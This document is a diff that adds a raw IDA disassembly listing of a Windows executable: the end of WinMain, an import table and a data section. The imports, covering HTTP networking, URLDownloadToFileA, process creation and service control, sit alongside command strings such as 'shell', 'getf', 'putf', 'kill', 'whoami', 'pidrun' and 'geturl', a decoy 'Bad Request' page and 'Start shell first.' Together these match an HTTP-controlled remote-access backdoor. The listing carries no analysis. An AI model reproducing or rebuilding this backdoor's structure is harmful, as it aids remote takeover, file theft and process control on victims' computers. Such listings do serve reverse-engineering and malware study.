+.text:00402A2C                 mov     eax, dword_4046B4
+.text:00402A31                 imul    eax, 0EA60h
+.text:00402A37                 push    eax
+.text:00402A37
+.text:00402A38                 call    ds:Sleep
+.text:00402A38
+.text:00402A38
+.text:00402A38
+.text:00402A38
+.text:00402A38
+.text:00402A3E                 jmp     short ProcessOrSleep
+.text:00402A40
+.text:00402A40
+.text:00402A40 EAXzero:
+.text:00402A40
+.text:00402A40                 xor     eax, eax
+.text:00402A40
+.text:00402A42
+.text:00402A42 Cleanup:
+.text:00402A42                 pop     edi
+.text:00402A43                 pop     esi
+.text:00402A44                 pop     ebx
+.text:00402A45                 leave
+.text:00402A46                 retn    10h
+.text:00402A46 _WinMain@16     endp
+.text:00402A46
+.text:00402A46
+.text:00402A49                 align 2
+.text:00402A4A
+.text:00402A50
+.text:00402A56
+.text:00402A5C
+.text:00402A62
+.text:00402A68
+.text:00402A6E
+.text:00402A74
+.text:00402A7A
+.text:00402A80
+.text:00402A86                 align 10h
+.text:00402A90
+.text:00402AAF
+.text:00402C0D                 align 2
+.text:00402C0E
+.text:00402C14
+.text:00402C1A
+.text:00402C2C
+.text:00402C2C
+.text:00402C2C
+.text:00402C2C
+.text:00402C2C
+.text:00402C2C UserMathErrorFunction proc near
+.text:00402C2C                 xor     eax, eax
+.text:00402C2E                 retn
+.text:00402C2E UserMathErrorFunction endp
+.text:00402C2E
+.text:00402C2F
+.text:00402C30
+.text:00402C36
+.text:00402C3C
+.text:00402C42
+.text:00402C48
+.text:00402C48
+.text:00402C48
+.text:00402C48 loc_402C48:
+.text:00402C48
+.text:00402C48
+.text:00402C48                 lea     ecx, [ebp+var_5C]
+.text:00402C4B                 jmp     MakeClean
+.text:00402C50
+.text:00402C50
+.text:00402C50 loc_402C50:
+.text:00402C50                 mov     eax, offset stru_403168
+.text:00402C55                 jmp     __CxxFrameHandler
+.text:00402C55
+.text:00402C55
+.text:00402C55
+.text:00402C5A                 align 4
+.text:00402C5C
+.text:00402C5C
+.text:00402C5C loc_402C5C:
+.text:00402C5C
+.text:00402C5C
+.text:00402C5C                 lea     ecx, [ebp+var_4C]
+.text:00402C5F                 jmp     MakeClean
+.text:00402C64
+.text:00402C64
+.text:00402C64 loc_402C64:
+.text:00402C64                 mov     eax, offset stru_403190
+.text:00402C69                 jmp     __CxxFrameHandler
+.text:00402C69
+.text:00402C69
+.text:00402C69
+.text:00402C6E                 align 200h
+.text:00402E00                 dd 80h dup(?)
+.text:00402E00 _text           ends
+.text:00402E00
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403000                 extrn CreateProcessAsUserA:dword
+.idata:00403000
+.idata:00403000
+.idata:00403000
+.idata:00403004
+.idata:00403004                 extrn CloseServiceHandle:dword
+.idata:00403004
+.idata:00403004
+.idata:00403008
+.idata:00403008                 extrn EnumServicesStatusExA:dword
+.idata:00403008
+.idata:00403008
+.idata:00403008
+.idata:0040300C
+.idata:0040300C                 extrn OpenSCManagerA:dword
+.idata:0040300C
+.idata:0040300C
+.idata:00403010
+.idata:00403010                 extrn ControlService:dword
+.idata:00403010
+.idata:00403010
+.idata:00403014
+.idata:00403014                 extrn OpenServiceA:dword
+.idata:00403014
+.idata:00403014
+.idata:00403014
+.idata:00403018
+.idata:00403018                 extrn StartServiceA:dword
+.idata:00403018
+.idata:00403018
+.idata:0040301C
+.idata:0040301C                 extrn OpenProcessToken:dword
+.idata:0040301C
+.idata:0040301C
+.idata:0040301C
+.idata:00403020
+.idata:00403024
+.idata:00403024
+.idata:00403024
+.idata:00403024
+.idata:00403024                 extrn GetComputerNameA:dword
+.idata:00403024
+.idata:00403024
+.idata:00403024
+.idata:00403028
+.idata:00403028                 extrn WriteFile:dword
+.idata:00403028
+.idata:00403028
+.idata:0040302C
+.idata:0040302C                 extrn ReadFile:dword
+.idata:0040302C
+.idata:0040302C
+.idata:00403030
+.idata:00403030                 extrn PeekNamedPipe:dword
+.idata:00403030
+.idata:00403030
+.idata:00403034
+.idata:00403034                 extrn GetExitCodeProcess:dword
+.idata:00403034
+.idata:00403034
+.idata:00403038
+.idata:00403038                 extrn CreateProcessA:dword
+.idata:00403038
+.idata:00403038
+.idata:00403038
+.idata:0040303C
+.idata:0040303C                 extrn OpenProcess:dword
+.idata:0040303C
+.idata:00403040
+.idata:00403040                 extrn GetFileAttributesA:dword
+.idata:00403040
+.idata:00403040
+.idata:00403044
+.idata:00403044                 extrn GetSystemDirectoryA:dword
+.idata:00403044
+.idata:00403044
+.idata:00403048
+.idata:00403048                 extrn Sleep:dword
+.idata:00403048
+.idata:0040304C
+.idata:0040304C                 extrn GetVolumeInformationA:dword
+.idata:0040304C
+.idata:0040304C
+.idata:00403050
+.idata:00403050                 extrn GetDriveTypeA:dword
+.idata:00403050
+.idata:00403050
+.idata:00403054
+.idata:00403054                 extrn lstrcatA:dword
+.idata:00403054
+.idata:00403058
+.idata:00403058                 extrn GetLogicalDrives:dword
+.idata:00403058
+.idata:00403058
+.idata:0040305C
+.idata:0040305C                 extrn __imp_Process32Next:dword
+.idata:0040305C
+.idata:00403060
+.idata:00403060                 extrn __imp_Process32First:dword
+.idata:00403060
+.idata:00403064
+.idata:00403064                 extrn __imp_CreateToolhelp32Snapshot:dword
+.idata:00403064
+.idata:00403068
+.idata:00403068                 extrn GetFileSize:dword
+.idata:00403068
+.idata:0040306C
+.idata:0040306C                 extrn CreateFileA:dword
+.idata:0040306C
+.idata:00403070
+.idata:00403070                 extrn GetCurrentProcess:dword
+.idata:00403070
+.idata:00403070
+.idata:00403074
+.idata:00403074                 extrn GetModuleHandleA:dword
+.idata:00403074
+.idata:00403074
+.idata:00403078
+.idata:00403078                 extrn CreatePipe:dword
+.idata:00403078
+.idata:00403078
+.idata:0040307C
+.idata:0040307C                 extrn GetWindowsDirectoryA:dword
+.idata:0040307C
+.idata:0040307C
+.idata:00403080
+.idata:00403080                 extrn SetCurrentDirectoryA:dword
+.idata:00403080
+.idata:00403080
+.idata:00403084
+.idata:00403084                 extrn CreateThread:dword
+.idata:00403084
+.idata:00403084
+.idata:00403088
+.idata:00403088                 extrn WaitForSingleObject:dword
+.idata:00403088
+.idata:00403088
+.idata:0040308C
+.idata:0040308C                 extrn CloseHandle:dword
+.idata:0040308C
+.idata:00403090
+.idata:00403090                 extrn TerminateProcess:dword
+.idata:00403090
+.idata:00403090
+.idata:00403090
+.idata:00403094
+.idata:00403094                 extrn ExpandEnvironmentStringsA:dword
+.idata:00403094
+.idata:00403094
+.idata:00403098
+.idata:00403098                 extrn GetLastError:dword
+.idata:00403098
+.idata:00403098
+.idata:0040309C
+.idata:0040309C                 extrn GetStartupInfoA:dword
+.idata:0040309C
+.idata:0040309C
+.idata:004030A0
+.idata:004030A4
+.idata:004030A4
+.idata:004030A4
+.idata:004030A4
+.idata:004030A4                 extrn atol:dword
+.idata:004030A4
+.idata:004030A4
+.idata:004030A8
+.idata:004030A8                 extrn sscanf:dword
+.idata:004030A8
+.idata:004030AC
+.idata:004030AC                 extrn strrchr:dword
+.idata:004030AC
+.idata:004030B0
+.idata:004030B0                 extrn _exit:dword
+.idata:004030B0
+.idata:004030B4                 extrn __imp__XcptFilter:dword
+.idata:004030B4
+.idata:004030B8
+.idata:004030B8                 extrn exit:dword
+.idata:004030B8
+.idata:004030BC
+.idata:004030BC                 extrn _acmdln:dword
+.idata:004030C0                 extrn __getmainargs:dword
+.idata:004030C0
+.idata:004030C4
+.idata:004030C4                 extrn __imp__initterm:dword
+.idata:004030C4
+.idata:004030C8
+.idata:004030C8                 extrn __setusermatherr:dword
+.idata:004030C8
+.idata:004030C8
+.idata:004030CC                 extrn _adjust_fdiv:dword
+.idata:004030D0
+.idata:004030D0                 extrn __p__commode:dword
+.idata:004030D0
+.idata:004030D4
+.idata:004030D4                 extrn __p__fmode:dword
+.idata:004030D4
+.idata:004030D8
+.idata:004030D8                 extrn __set_app_type:dword
+.idata:004030D8
+.idata:004030DC                 extrn __imp__except_handler3:dword
+.idata:004030DC
+.idata:004030E0
+.idata:004030E0                 extrn __imp__controlfp:dword
+.idata:004030E0
+.idata:004030E4
+.idata:004030E4                 extrn __imp_??3@YAXPAX@Z:dword
+.idata:004030E4
+.idata:004030E8
+.idata:004030E8                 extrn __imp_strlen:dword
+.idata:004030EC
+.idata:004030EC                 extrn __imp_strcpy:dword
+.idata:004030F0
+.idata:004030F0                 extrn strstr:dword
+.idata:004030F0
+.idata:004030F4
+.idata:004030F4                 extrn __imp_??2@YAPAXI@Z:dword
+.idata:004030F4
+.idata:004030F8
+.idata:004030F8                 extrn sprintf:dword
+.idata:004030F8
+.idata:004030FC
+.idata:004030FC                 extrn atoi:dword
+.idata:004030FC
+.idata:00403100
+.idata:00403100                 extrn _strcmpi:dword
+.idata:00403100
+.idata:00403104
+.idata:00403104                 extrn __imp_memset:dword
+.idata:00403108
+.idata:00403108                 extrn __imp_strcat:dword
+.idata:0040310C                 extrn __imp___CxxFrameHandler:dword
+.idata:0040310C
+.idata:00403110
+.idata:00403114
+.idata:00403114
+.idata:00403114
+.idata:00403114
+.idata:00403114                 extrn __imp_GetUserNameExA:dword
+.idata:00403114
+.idata:00403114
+.idata:00403118
+.idata:0040311C
+.idata:0040311C
+.idata:0040311C
+.idata:0040311C
+.idata:0040311C                 extrn HttpSendRequestA:dword
+.idata:0040311C
+.idata:0040311C
+.idata:00403120
+.idata:00403120                 extrn InternetQueryOptionA:dword
+.idata:00403120
+.idata:00403120
+.idata:00403124
+.idata:00403124                 extrn InternetCloseHandle:dword
+.idata:00403124
+.idata:00403124
+.idata:00403128
+.idata:00403128                 extrn InternetConnectA:dword
+.idata:00403128
+.idata:00403128
+.idata:0040312C
+.idata:0040312C                 extrn HttpOpenRequestA:dword
+.idata:0040312C
+.idata:0040312C
+.idata:00403130
+.idata:00403130                 extrn HttpAddRequestHeadersA:dword
+.idata:00403130
+.idata:00403130
+.idata:00403130
+.idata:00403134
+.idata:00403134                 extrn InternetOpenA:dword
+.idata:00403134
+.idata:00403134
+.idata:00403138
+.idata:00403138                 extrn InternetReadFile:dword
+.idata:00403138
+.idata:00403138
+.idata:0040313C
+.idata:0040313C                 extrn InternetSetOptionA:dword
+.idata:0040313C
+.idata:0040313C
+.idata:00403140
+.idata:00403144
+.idata:00403144
+.idata:00403144
+.idata:00403144
+.idata:00403144                 extrn __imp_URLDownloadToFileA:dword
+.idata:00403144
+.idata:00403144
+.idata:00403148
+.idata:00403148
+.rdata:0040314C
+.rdata:0040314C
+.rdata:0040314C
+.rdata:0040314C
+.rdata:0040314C _rdata          segment para public 'DATA' use32
+.rdata:0040314C                 assume cs:_rdata
+.rdata:0040314C
+.rdata:0040314C                 align 10h
+.rdata:00403150 off_403150      dd offset loc_401000
+.rdata:00403150
+.rdata:00403154                 align 8
+.rdata:00403158 stru_403158     _SCOPETABLE_ENTRY <0FFFFFFFFh, offset loc_402BED, offset loc_402C01>
+.rdata:00403158
+.rdata:00403164                 align 8
+.rdata:00403168 stru_403168     FuncInfoV1 <19930520h, 1, offset stru_403188, 0, 0, 0, 0>
+.rdata:00403168
+.rdata:00403184                 db    0
+.rdata:00403185                 db    0
+.rdata:00403186                 db    0
+.rdata:00403187                 db    0
+.rdata:00403188 stru_403188     UnwindMapEntry <-1, offset loc_402C48>
+.rdata:00403188
+.rdata:00403190 stru_403190     FuncInfoV1 <19930520h, 1, offset stru_4031B0, 0, 0, 0, 0>
+.rdata:00403190
+.rdata:004031AC                 db    0
+.rdata:004031AD                 db    0
+.rdata:004031AE                 db    0
+.rdata:004031AF                 db    0
+.rdata:004031B0 stru_4031B0     UnwindMapEntry <-1, offset loc_402C5C>
+.rdata:004031B0
+.rdata:004031B8 __IMPORT_DESCRIPTOR_KERNEL32 dd rva off_403268
+.rdata:004031BC                 dd 0
+.rdata:004031C0                 dd 0
+.rdata:004031C4                 dd rva aKernel32Dll
+.rdata:004031C8                 dd rva GetComputerNameA
+.rdata:004031CC __IMPORT_DESCRIPTOR_MSVCRT dd rva off_4032E8
+.rdata:004031D0                 dd 0
+.rdata:004031D4                 dd 0
+.rdata:004031D8                 dd rva aMsvcrtDll
+.rdata:004031DC                 dd rva atol
+.rdata:004031E0 __IMPORT_DESCRIPTOR_WININET dd rva off_403360
+.rdata:004031E4                 dd 0
+.rdata:004031E8                 dd 0
+.rdata:004031EC                 dd rva aWininetDll
+.rdata:004031F0                 dd rva HttpSendRequestA
+.rdata:004031F4 __IMPORT_DESCRIPTOR_ADVAPI32 dd rva off_403244
+.rdata:004031F8                 dd 0
+.rdata:004031FC                 dd 0
+.rdata:00403200                 dd rva aAdvapi32Dll
+.rdata:00403204                 dd rva CreateProcessAsUserA
+.rdata:00403208 __IMPORT_DESCRIPTOR_urlmon dd rva off_403388
+.rdata:0040320C                 dd 0
+.rdata:00403210                 dd 0
+.rdata:00403214                 dd rva aUrlmonDll
+.rdata:00403218                 dd rva __imp_URLDownloadToFileA
+.rdata:0040321C __IMPORT_DESCRIPTOR_Secur32 dd rva off_403358
+.rdata:00403220                 dd 0
+.rdata:00403224                 dd 0
+.rdata:00403228                 dd rva aSecur32Dll
+.rdata:0040322C                 dd rva __imp_GetUserNameExA
+.rdata:00403230                 db    0
+.rdata:00403231                 db    0
+.rdata:00403232                 db    0
+.rdata:00403233                 db    0
+.rdata:00403234                 db    0
+.rdata:00403235                 db    0
+.rdata:00403236                 db    0
+.rdata:00403237                 db    0
+.rdata:00403238                 db    0
+.rdata:00403239                 db    0
+.rdata:0040323A                 db    0
+.rdata:0040323B                 db    0
+.rdata:0040323C                 db    0
+.rdata:0040323D                 db    0
+.rdata:0040323E                 db    0
+.rdata:0040323F                 db    0
+.rdata:00403240                 db    0
+.rdata:00403241                 db    0
+.rdata:00403242                 db    0
+.rdata:00403243                 db    0
+.rdata:00403244
+.rdata:00403244
+.rdata:00403244
+.rdata:00403244 off_403244      dd rva word_4037DC
+.rdata:00403248                 dd rva word_403808
+.rdata:0040324C                 dd rva word_40381E
+.rdata:00403250                 dd rva word_403836
+.rdata:00403254                 dd rva word_403848
+.rdata:00403258                 dd rva word_40385A
+.rdata:0040325C                 dd rva word_40386A
+.rdata:00403260                 dd rva word_4037F4
+.rdata:00403264                 dd 0
+.rdata:00403268
+.rdata:00403268
+.rdata:00403268
+.rdata:00403268 off_403268      dd rva word_40342E
+.rdata:0040326C                 dd rva word_403442
+.rdata:00403270                 dd rva word_40344E
+.rdata:00403274                 dd rva word_40345A
+.rdata:00403278                 dd rva word_40346A
+.rdata:0040327C                 dd rva word_403480
+.rdata:00403280                 dd rva word_403492
+.rdata:00403284                 dd rva word_4034A0
+.rdata:00403288                 dd rva word_4034B6
+.rdata:0040328C                 dd rva word_403426
+.rdata:00403290                 dd rva word_4034E8
+.rdata:00403294                 dd rva word_403500
+.rdata:00403298                 dd rva word_403510
+.rdata:0040329C                 dd rva word_40351C
+.rdata:004032A0                 dd rva word_403530
+.rdata:004032A4                 dd rva word_403540
+.rdata:004032A8                 dd rva word_403552
+.rdata:004032AC                 dd rva word_40356E
+.rdata:004032B0                 dd rva word_40357C
+.rdata:004032B4                 dd rva word_40358A
+.rdata:004032B8                 dd rva word_4038C8
+.rdata:004032BC                 dd rva word_403418
+.rdata:004032C0                 dd rva word_403400
+.rdata:004032C4                 dd rva word_4033E8
+.rdata:004032C8                 dd rva word_4033D8
+.rdata:004032CC                 dd rva word_4033C2
+.rdata:004032D0                 dd rva word_4033B4
+.rdata:004032D4                 dd rva word_4033A0
+.rdata:004032D8                 dd rva word_4034CC
+.rdata:004032DC                 dd rva word_403390
+.rdata:004032E0                 dd rva word_4038DC
+.rdata:004032E4                 dd 0
+.rdata:004032E8
+.rdata:004032E8
+.rdata:004032E8
+.rdata:004032E8 off_4032E8      dd rva word_403626
+.rdata:004032EC                 dd rva word_403638
+.rdata:004032F0                 dd rva word_403642
+.rdata:004032F4                 dd rva word_403658
+.rdata:004032F8                 dd rva word_403660
+.rdata:004032FC                 dd rva word_40366E
+.rdata:00403300                 dd rva word_403676
+.rdata:00403304                 dd rva word_403680
+.rdata:00403308                 dd rva word_403690
+.rdata:0040330C                 dd rva word_40369C
+.rdata:00403310                 dd rva word_4036B0
+.rdata:00403314                 dd rva word_4036C0
+.rdata:00403318                 dd rva word_4036D0
+.rdata:0040331C                 dd rva word_4036DE
+.rdata:00403320                 dd rva word_4036F0
+.rdata:00403324                 dd rva word_403704
+.rdata:00403328                 dd rva word_4035AC
+.rdata:0040332C                 dd rva word_4035BC
+.rdata:00403330                 dd rva word_4035C6
+.rdata:00403334                 dd rva word_40362E
+.rdata:00403338                 dd rva word_4035D0
+.rdata:0040333C                 dd rva word_4035E0
+.rdata:00403340                 dd rva word_4035EA
+.rdata:00403344                 dd rva word_4035F2
+.rdata:00403348                 dd rva word_4035FE
+.rdata:0040334C                 dd rva word_403608
+.rdata:00403350                 dd rva word_403612
+.rdata:00403354                 dd 0
+.rdata:00403358
+.rdata:00403358
+.rdata:00403358
+.rdata:00403358 off_403358      dd rva word_4038AA
+.rdata:0040335C                 dd 0
+.rdata:00403360
+.rdata:00403360
+.rdata:00403360
+.rdata:00403360 off_403360      dd rva word_403792
+.rdata:00403364                 dd rva word_40377A
+.rdata:00403368                 dd rva word_4037BA
+.rdata:0040336C                 dd rva word_403740
+.rdata:00403370                 dd rva word_40372C
+.rdata:00403374                 dd rva word_403712
+.rdata:00403378                 dd rva word_40376A
+.rdata:0040337C                 dd rva word_4037A6
+.rdata:00403380                 dd rva word_403754
+.rdata:00403384                 dd 0
+.rdata:00403388
+.rdata:00403388
+.rdata:00403388
+.rdata:00403388 off_403388      dd rva word_403888
+.rdata:0040338C                 dd 0
+.rdata:00403390 word_403390     dw 168h
+.rdata:00403392                 db 'GetLastError',0
+.rdata:0040339F                 align 10h
+.rdata:004033A0 word_4033A0     dw 346h
+.rdata:004033A2                 db 'TerminateProcess',0
+.rdata:004033B3                 align 4
+.rdata:004033B4 word_4033B4     dw 31h
+.rdata:004033B6                 db 'CloseHandle',0
+.rdata:004033C2 word_4033C2     dw 37Ah
+.rdata:004033C4                 db 'WaitForSingleObject',0
+.rdata:004033D8 word_4033D8     dw 6Ch
+.rdata:004033DA                 db 'CreateThread',0
+.rdata:004033E7                 align 4
+.rdata:004033E8 word_4033E8     dw 2F7h
+.rdata:004033EA                 db 'SetCurrentDirectoryA',0
+.rdata:004033FF                 align 10h
+.rdata:00403400 word_403400     dw 1E5h
+.rdata:00403402                 db 'GetWindowsDirectoryA',0
+.rdata:00403417                 align 4
+.rdata:00403418 word_403418     dw 61h
+.rdata:0040341A                 db 'CreatePipe',0
+.rdata:00403425                 align 2
+.rdata:00403426 word_403426     dw 33Eh
+.rdata:00403428                 db 'Sleep',0
+.rdata:0040342E word_40342E     dw 10Dh
+.rdata:00403430                 db 'GetComputerNameA',0
+.rdata:00403441                 align 2
+.rdata:00403442 word_403442     dw 38Bh
+.rdata:00403444                 db 'WriteFile',0
+.rdata:0040344E word_40344E     dw 2A3h
+.rdata:00403450                 db 'ReadFile',0
+.rdata:00403459                 align 2
+.rdata:0040345A word_40345A     dw 27Fh
+.rdata:0040345C                 db 'PeekNamedPipe',0
+.rdata:0040346A word_40346A     dw 152h
+.rdata:0040346C                 db 'GetExitCodeProcess',0
+.rdata:0040347F                 align 10h
+.rdata:00403480 word_403480     dw 62h
+.rdata:00403482                 db 'CreateProcessA',0
+.rdata:00403491                 align 2
+.rdata:00403492 word_403492     dw 274h
+.rdata:00403494                 db 'OpenProcess',0
+.rdata:004034A0 word_4034A0     dw 156h
+.rdata:004034A2                 db 'GetFileAttributesA',0
+.rdata:004034B5                 align 2
+.rdata:004034B6 word_4034B6     dw 1B6h
+.rdata:004034B8                 db 'GetSystemDirectoryA',0
+.rdata:004034CC word_4034CC     dw 0B9h
+.rdata:004034CE                 db 'ExpandEnvironmentStringsA',0
+.rdata:004034E8 word_4034E8     dw 1DDh
+.rdata:004034EA                 db 'GetVolumeInformationA',0
+.rdata:00403500 word_403500     dw 14Bh
+.rdata:00403502                 db 'GetDriveTypeA',0
+.rdata:00403510 word_403510     dw 3A4h
+.rdata:00403512                 db 'lstrcatA',0
+.rdata:0040351B                 align 4
+.rdata:0040351C word_40351C     dw 16Fh
+.rdata:0040351E                 db 'GetLogicalDrives',0
+.rdata:0040352F                 align 10h
+.rdata:00403530 word_403530     dw 286h
+.rdata:00403532                 db 'Process32Next',0
+.rdata:00403540 word_403540     dw 284h
+.rdata:00403542                 db 'Process32First',0
+.rdata:00403551                 align 2
+.rdata:00403552 word_403552     dw 6Fh
+.rdata:00403554                 db 'CreateToolhelp32Snapshot',0
+.rdata:0040356D                 align 2
+.rdata:0040356E word_40356E     dw 15Bh
+.rdata:00403570                 db 'GetFileSize',0
+.rdata:0040357C word_40357C     dw 4Fh
+.rdata:0040357E                 db 'CreateFileA',0
+.rdata:0040358A word_40358A     dw 13Bh
+.rdata:0040358C                 db 'GetCurrentProcess',0
+.rdata:0040359E aKernel32Dll    db 'KERNEL32.dll',0
+.rdata:004035AB                 align 4
+.rdata:004035AC word_4035AC     dw 10h
+.rdata:004035AE                 db '??3@YAXPAX@Z',0
+.rdata:004035BB                 align 4
+.rdata:004035BC word_4035BC     dw 2BEh
+.rdata:004035BE                 db 'strlen',0
+.rdata:004035C5                 align 2
+.rdata:004035C6 word_4035C6     dw 2BAh
+.rdata:004035C8                 db 'strcpy',0
+.rdata:004035CF                 align 10h
+.rdata:004035D0 word_4035D0     dw 0Fh
+.rdata:004035D2                 db '??2@YAPAXI@Z',0
+.rdata:004035DF                 align 10h
+.rdata:004035E0 word_4035E0     dw 2B2h
+.rdata:004035E2                 db 'sprintf',0
+.rdata:004035EA word_4035EA     dw 23Dh
+.rdata:004035EC                 db 'atoi',0
+.rdata:004035F1                 align 2
+.rdata:004035F2 word_4035F2     dw 1BDh
+.rdata:004035F4                 db '_strcmpi',0
+.rdata:004035FD                 align 2
+.rdata:004035FE word_4035FE     dw 299h
+.rdata:00403600                 db 'memset',0
+.rdata:00403607                 align 4
+.rdata:00403608 word_403608     dw 2B6h
+.rdata:0040360A                 db 'strcat',0
+.rdata:00403611                 align 2
+.rdata:00403612 word_403612     dw 49h
+.rdata:00403614                 db '__CxxFrameHandler',0
+.rdata:00403626 word_403626     dw 23Eh
+.rdata:00403628                 db 'atol',0
+.rdata:0040362D                 align 2
+.rdata:0040362E word_40362E     dw 2C5h
+.rdata:00403630                 db 'strstr',0
+.rdata:00403637                 align 4
+.rdata:00403638 word_403638     dw 2B5h
+.rdata:0040363A                 db 'sscanf',0
+.rdata:00403641                 align 2
+.rdata:00403642 word_403642     dw 2C3h
+.rdata:00403644                 db 'strrchr',0
+.rdata:0040364C aMsvcrtDll      db 'MSVCRT.dll',0
+.rdata:00403657                 align 4
+.rdata:00403658 word_403658     dw 0D3h
+.rdata:0040365A                 db '_exit',0
+.rdata:00403660 word_403660     dw 48h
+.rdata:00403662                 db '_XcptFilter',0
+.rdata:0040366E word_40366E     dw 249h
+.rdata:00403670                 db 'exit',0
+.rdata:00403675                 align 2
+.rdata:00403676 word_403676     dw 8Fh
+.rdata:00403678                 db '_acmdln',0
+.rdata:00403680 word_403680     dw 58h
+.rdata:00403682                 db '__getmainargs',0
+.rdata:00403690 word_403690     dw 10Fh
+.rdata:00403692                 db '_initterm',0
+.rdata:0040369C word_40369C     dw 83h
+.rdata:0040369E                 db '__setusermatherr',0
+.rdata:004036AF                 align 10h
+.rdata:004036B0 word_4036B0     dw 9Dh
+.rdata:004036B2                 db '_adjust_fdiv',0
+.rdata:004036BF                 align 10h
+.rdata:004036C0 word_4036C0     dw 6Ah
+.rdata:004036C2                 db '__p__commode',0
+.rdata:004036CF                 align 10h
+.rdata:004036D0 word_4036D0     dw 6Fh
+.rdata:004036D2                 db '__p__fmode',0
+.rdata:004036DD                 align 2
+.rdata:004036DE word_4036DE     dw 81h
+.rdata:004036E0                 db '__set_app_type',0
+.rdata:004036EF                 align 10h
+.rdata:004036F0 word_4036F0     dw 0CAh
+.rdata:004036F2                 db '_except_handler3',0
+.rdata:00403703                 align 4
+.rdata:00403704 word_403704     dw 0B7h
+.rdata:00403706                 db '_controlfp',0
+.rdata:00403711                 align 2
+.rdata:00403712 word_403712     dw 50h
+.rdata:00403714                 db 'HttpAddRequestHeadersA',0
+.rdata:0040372B                 align 4
+.rdata:0040372C word_40372C     dw 55h
+.rdata:0040372E                 db 'HttpOpenRequestA',0
+.rdata:0040373F                 align 10h
+.rdata:00403740 word_403740     dw 6Fh
+.rdata:00403742                 db 'InternetConnectA',0
+.rdata:00403753                 align 4
+.rdata:00403754 word_403754     dw 0A7h
+.rdata:00403756                 db 'InternetSetOptionA',0
+.rdata:00403769                 align 2
+.rdata:0040376A word_40376A     dw 92h
+.rdata:0040376C                 db 'InternetOpenA',0
+.rdata:0040377A word_40377A     dw 98h
+.rdata:0040377C                 db 'InternetQueryOptionA',0
+.rdata:00403791                 align 2
+.rdata:00403792 word_403792     dw 59h
+.rdata:00403794                 db 'HttpSendRequestA',0
+.rdata:004037A5                 align 2
+.rdata:004037A6 word_4037A6     dw 9Ah
+.rdata:004037A8                 db 'InternetReadFile',0
+.rdata:004037B9                 align 2
+.rdata:004037BA word_4037BA     dw 69h
+.rdata:004037BC                 db 'InternetCloseHandle',0
+.rdata:004037D0 aWininetDll     db 'WININET.dll',0
+.rdata:004037DC word_4037DC     dw 5Fh
+.rdata:004037DE                 db 'CreateProcessAsUserA',0
+.rdata:004037F3                 align 4
+.rdata:004037F4 word_4037F4     dw 1AAh
+.rdata:004037F6                 db 'OpenProcessToken',0
+.rdata:00403807                 align 4
+.rdata:00403808 word_403808     dw 3Eh
+.rdata:0040380A                 db 'CloseServiceHandle',0
+.rdata:0040381D                 align 2
+.rdata:0040381E word_40381E     dw 0D2h
+.rdata:00403820                 db 'EnumServicesStatusExA',0
+.rdata:00403836 word_403836     dw 1ABh
+.rdata:00403838                 db 'OpenSCManagerA',0
+.rdata:00403847                 align 4
+.rdata:00403848 word_403848     dw 42h
+.rdata:0040384A                 db 'ControlService',0
+.rdata:00403859                 align 2
+.rdata:0040385A word_40385A     dw 1ADh
+.rdata:0040385C                 db 'OpenServiceA',0
+.rdata:00403869                 align 2
+.rdata:0040386A word_40386A     dw 23Fh
+.rdata:0040386C                 db 'StartServiceA',0
+.rdata:0040387A aAdvapi32Dll    db 'ADVAPI32.dll',0
+.rdata:00403887                 align 4
+.rdata:00403888 word_403888     dw 48h
+.rdata:0040388A                 db 'URLDownloadToFileA',0
+.rdata:0040389D                 align 2
+.rdata:0040389E aUrlmonDll      db 'urlmon.dll',0
+.rdata:004038A9                 align 2
+.rdata:004038AA word_4038AA     dw 18h
+.rdata:004038AC                 db 'GetUserNameExA',0
+.rdata:004038BB                 align 4
+.rdata:004038BC aSecur32Dll     db 'Secur32.dll',0
+.rdata:004038C8 word_4038C8     dw 175h
+.rdata:004038CA                 db 'GetModuleHandleA',0
+.rdata:004038DB                 align 4
+.rdata:004038DC word_4038DC     dw 1ACh
+.rdata:004038DE                 db 'GetStartupInfoA',0
+.rdata:004038EE                 align 800h
+.rdata:004038EE _rdata          ends
+.rdata:004038EE
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000
+.data:00404000 _data           segment para public 'DATA' use32
+.data:00404000                 assume cs:_data
+.data:00404000
+.data:00404000
+.data:00404000 dword_404000    dd 0
+.data:00404004
+.data:00404004 dword_404004    dd 0
+.data:00404008
+.data:00404008 First           dd 0
+.data:0040400C
+.data:0040400C Last            dd 0
+.data:00404010
+.data:00404010 szVerb          db 'GET',0
+.data:00404014
+.data:00404014 Format          db 'Content-Length: %d',0Dh,0Ah,0
+.data:00404014
+.data:00404014
+.data:00404029                 align 4
+.data:0040402C
+.data:0040402C aShell          db 'shell',0
+.data:00404032                 align 4
+.data:00404034 aList           db 'list',0
+.data:00404039                 align 4
+.data:0040403C aKill           db 'kill',0
+.data:00404041                 align 4
+.data:00404044 aGetf           db 'getf',0
+.data:00404049                 align 4
+.data:0040404C aPutf_0         db 'putf',0
+.data:00404051                 align 4
+.data:00404054 aStart          db 'start',0
+.data:0040405A                 align 4
+.data:0040405C aWhoami         db 'whoami',0
+.data:00404063                 align 4
+.data:00404064 aQuit           db 'quit',0
+.data:00404069                 align 4
+.data:0040406C aV              db 'v',0
+.data:0040406E                 db    0
+.data:0040406F                 db    0
+.data:00404070                 db    0
+.data:00404071                 db    0
+.data:00404072                 db    0
+.data:00404073                 db    0
+.data:00404074 aPidrun         db 'pidrun',0
+.data:0040407B                 db    0
+.data:0040407C aGeturl         db 'geturl'
+.data:00404082                 db    0
+.data:00404083                 db    0
+.data:00404084
+.data:00404084 aSleepTime      db 'Sleep Time:',0
+.data:00404084
+.data:00404090
+.data:00404090 aStartShellFirs db 'Start shell first.',0Dh,0Ah,0
+.data:00404090
+.data:004040A5                 align 4
+.data:004040A8 a20111117       db '20111117',0Dh,0Ah,0
+.data:004040B3                 align 4
+.data:004040B4
+.data:004040B4 asc_4040B4      db 0Dh,0Ah,0
+.data:004040B4
+.data:004040B7                 align 4
+.data:004040B8
+.data:004040B8 String1         db '<h1>Bad Request (Invalid Hostname)</h1>',0
+.data:004040B8
+.data:004040E0
+.data:004040E0 asc_4040E0      db '$',0
+.data:004040E2                 align 4
+.data:004040E4
+.data:004040E4 aSConnected     db 0Dh,0Ah
+.data:004040E6                 db '%s Connected!',0Dh,0Ah,0
